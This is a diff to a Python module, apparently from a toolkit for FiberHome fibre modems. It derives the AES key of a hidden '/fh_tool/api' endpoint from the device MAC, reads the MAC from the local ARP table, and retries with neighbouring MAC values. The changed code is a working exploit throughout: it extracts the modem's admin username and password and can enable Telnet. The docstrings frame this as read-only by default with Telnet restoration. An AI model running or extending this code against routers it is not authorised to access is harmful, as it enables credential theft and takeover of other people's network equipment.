@@ -27,17 +27,30 @@
 本模块默认只读。`enable_telnet=True` 时：只有 23 端口当前**未**开放才调用
 TelnetEnable(1)；`restore=True` 时只把“本次开启成功的”关回 0（原本已开的不动）。
 不会把原本已开的 Telnet 关掉。
+
+依赖：`cryptography` 可选。有就用它（更快），没有就退回 `ontkit.aes`
+（纯标准库实现，见 `tests/test_aes.py`）。这样仓库“标准库即可”的承诺成立，
+而且缺包时 probe 不会把烽火 Pro 设备误判成“未匹配到已知框架”。
 """
 import base64
 import hashlib
 import json
+import os
 import re
 import socket
+import subprocess
 import time
 
-from cryptography.hazmat.primitives.ciphers import Cipher, algorithms, modes
-
+from . import aes as _aes
 from .core import Http, log
+
+try:  # 可选加速路径；缺失时用纯标准库实现
+    from cryptography.hazmat.primitives.ciphers import Cipher as _Cipher
+    from cryptography.hazmat.primitives.ciphers import algorithms as _algorithms
+    from cryptography.hazmat.primitives.ciphers import modes as _modes
+    HAVE_CRYPTOGRAPHY = True
+except ImportError:  # pragma: no cover - 取决于运行环境
+    HAVE_CRYPTOGRAPHY = False
 
 API_PATH = "/fh_tool/api"
 SESSION_PATH = "/fh_api/tmp/FHNCAPIS"
@@ -62,6 +75,73 @@ def normalize_mac(mac):
     return hexonly.upper()
 
 
+_MAC_RE = re.compile(r"\b([0-9A-Fa-f]{2}(?::[0-9A-Fa-f]{2}|-[0-9A-Fa-f]{2}){5})\b")
+
+
+def mac_candidates(mac):
+    """MAC 候选：原值、+1、-1。
+
+    烽火机型的标签 MAC（ONU/GPON 口）与 br0（LAN 口）MAC 常差 1，
+    `/fh_tool/api` 的密钥按设备内部那个 MAC 派生，给错一个就解不开。
+    """
+    try:
+        base = normalize_mac(mac)
+    except ValueError:
+        return [mac]
+    number = int(base, 16)
+    out = [base]
+    for delta in (1, -1):
+        value = number + delta
+        if 0 <= value <= 0xFFFFFFFFFFFF:
+            out.append("%012X" % value)
+    return out
+
+
+def parse_neighbour_mac(text, host):
+    """从邻居表（ARP / ip neigh）输出里挑出属于 host 那一行的 MAC。
+
+    兼容 `ip neigh`（lladdr aa:bb:...）、macOS/BSD `arp -n`（at aa:bb:...）
+    和 Windows `arp -a` / `ipconfig /arp`（aa-bb-cc-dd-ee-ff）。
+    """
+    if not text or not host:
+        return ""
+    # 用词边界匹配，避免把 192.168.1.1 误配到 192.168.1.10 上
+    ip_re = re.compile(r"(?<![0-9.])%s(?![0-9])" % re.escape(host))
+    for line in text.splitlines():
+        if not ip_re.search(line):
+            continue
+        found = _MAC_RE.search(line)
+        if found:
+            return found.group(1).replace("-", ":").upper()
+    return ""
+
+
+def _neighbour_commands(host):
+    """按平台给出读取邻居表的命令组合。"""
+    if os.name == "nt":
+        return [["arp", "-a", host], ["ipconfig", "/arp"]]
+    return [["ip", "neigh", "show", host], ["arp", "-n", host]]
+
+
+def discover_mac(host, timeout=4):
+    """从本机邻居表里找 host 的 MAC；找不到返回空串。
+
+    设备与本机同网段时可直接用它派生 `/fh_tool/api` 的 AES 密钥，
+    不用再翻背签。设备在路由后面（本机不在同一网段）时找不到，属正常。
+    """
+    for cmd in _neighbour_commands(host):
+        try:
+            proc = subprocess.run(cmd, stdout=subprocess.PIPE,
+                                  stderr=subprocess.DEVNULL, timeout=timeout)
+        except (OSError, subprocess.SubprocessError):
+            continue
+        out = (proc.stdout or b"").decode("utf-8", "replace")
+        mac = parse_neighbour_mac(out, host)
+        if mac:
+            return mac
+    return ""
+
+
 def derive(mac):
     """sha256(MAC) 摘要按固定步长抽 16 个十六进制字符做 key / iv（ASCII）。"""
     digest = hashlib.sha256(normalize_mac(mac).encode("ascii")).hexdigest()
@@ -75,21 +155,26 @@ def _pkcs7(raw):
     return raw + bytes([pad]) * pad
 
 
-def encrypt_payload(payload, key, iv):
+def encrypt_payload(payload, key, iv, backend=None):
     """紧凑 JSON → PKCS7 → AES-128-CBC → Base64（ASCII 字符串）。"""
     raw = json.dumps(payload, separators=(",", ":"), ensure_ascii=False).encode("utf-8")
-    enc = Cipher(algorithms.AES(key), modes.CBC(iv)).encryptor()
+    if backend == "aes" or (backend is None and not HAVE_CRYPTOGRAPHY):
+        return base64.b64encode(_aes.cbc_encrypt(raw, key, iv)).decode("ascii")
+    enc = _Cipher(_algorithms.AES(key), _modes.CBC(iv)).encryptor()
     return base64.b64encode(enc.update(_pkcs7(raw)) + enc.finalize()).decode("ascii")
 
 
-def decrypt_body(body, key, iv):
+def decrypt_body(body, key, iv, backend=None):
     """Base64 → AES-128-CBC → 去 PKCS7，返回 JSON 文本。"""
     data = base64.b64decode((body or "").strip().strip('"'))
-    dec = Cipher(algorithms.AES(key), modes.CBC(iv)).decryptor()
-    raw = dec.update(data) + dec.finalize()
-    pad = raw[-1] if raw else 0
-    if 1 <= pad <= 16 and raw.endswith(bytes([pad]) * pad):
-        raw = raw[:-pad]
+    if backend == "aes" or (backend is None and not HAVE_CRYPTOGRAPHY):
+        raw = _aes.cbc_decrypt(data, key, iv)
+    else:
+        dec = _Cipher(_algorithms.AES(key), _modes.CBC(iv)).decryptor()
+        raw = dec.update(data) + dec.finalize()
+        pad = raw[-1] if raw else 0
+        if 1 <= pad <= 16 and raw.endswith(bytes([pad]) * pad):
+            raw = raw[:-pad]
     return raw.decode("utf-8", "replace")
 
 
@@ -288,16 +373,35 @@ def extract(host, mac, port=DEFAULT_PORT, timeout=8, enable_telnet=False,
     fh = FiberHomePro(host, port, timeout)
     out = {"ok": False, "reason": "", "detail": "", "device": {}, "adminname": "",
            "adminpwd": "", "telnet": {}}
+    used_mac = mac
     try:
         dev = fh.get_dev_info(mac)
     except RpcError as e:
-        out["reason"], out["detail"] = e.reason, e.detail
-        log("WARN", "GetDevInfo 失败：%s（%s）" % (e.reason, e.detail))
-        return out
+        # 密钥派生失败多半是 MAC 不对（标签 MAC 与 br0 常差 1），换 ±1 再试。
+        # MAC 不对时设备多半直接回 403（它解不开），所以 403 也要重试。
+        if e.reason in ("http_403", "decrypt_failed", "bad_response"):
+            for cand in mac_candidates(mac)[1:]:
+                try:
+                    dev = fh.get_dev_info(cand)
+                except RpcError:
+                    continue
+                used_mac = cand
+                log("INFO", "MAC %s 解不开，改用 %s 成功"
+                    "（br0 与标签 MAC 常差 1）" % (mac, cand))
+                break
+            else:
+                out["reason"], out["detail"] = e.reason, e.detail
+                log("WARN", "GetDevInfo 失败：%s（%s）" % (e.reason, e.detail))
+                return out
+        else:
+            out["reason"], out["detail"] = e.reason, e.detail
+            log("WARN", "GetDevInfo 失败：%s（%s）" % (e.reason, e.detail))
+            return out
     out["device"] = dev
+    out["mac_used"] = used_mac
 
     try:
-        admin = fh.get_admin_account(mac)
+        admin = fh.get_admin_account(used_mac)
     except RpcError as e:
         out["reason"], out["detail"] = e.reason, e.detail
         log("WARN", "GetAdminAccount 失败：%s（%s）" % (e.reason, e.detail))
@@ -306,12 +410,12 @@ def extract(host, mac, port=DEFAULT_PORT, timeout=8, enable_telnet=False,
     out["adminpwd"] = str(admin.get("adminpwd") or "")
 
     try:
-        out["telnet"] = fh.get_telnet_info(mac)
+        out["telnet"] = fh.get_telnet_info(used_mac)
     except RpcError as e:
         out["telnet_error"] = e.reason
 
     if enable_telnet:
-        _apply_telnet_state(fh, out, host, mac, timeout, restore, telnet_port)
+        _apply_telnet_state(fh, out, host, used_mac, timeout, restore, telnet_port)
 
     out["ok"] = bool(out["adminpwd"])
     if not out["ok"]:
